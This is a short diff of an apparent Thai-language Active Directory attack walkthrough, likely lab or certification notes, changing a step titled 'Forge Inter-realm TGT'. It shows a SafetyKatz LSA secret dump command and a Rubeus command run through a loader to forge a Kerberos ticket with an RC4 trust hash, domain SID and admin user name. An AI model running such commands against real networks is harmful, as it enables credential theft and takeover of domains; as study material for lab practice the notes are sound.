@@ -92,7 +92,7 @@ SafetyKatz.exe -Command '"lsadump::lsa /patch"'
 **ขั้นที่ 2 — Forge Inter-realm TGT**
 
 ```powershell
-.\Loader.exe -path .\Rubeus.exe -args evasive-silver /service:krbtgt/tech.corp /rc4:837402eafa59aa1cc1155ed08f112df3 /sid:S-1-5-21-1600556212-896947471-994435180 /ldap /user:techadmin /nowrap
+.\Loader.exe -path .\Rubeus.exe -args evasive-silver /service:krbtgt/tech.corp /rc4:837402eafa59aa1cc1155ed08f112df3 /sid:S-1-5-21-3132463012-610816204-3671931044 /ldap /user:finadmin /nowrap
 ```
 
 ค่าสำคัญครับ
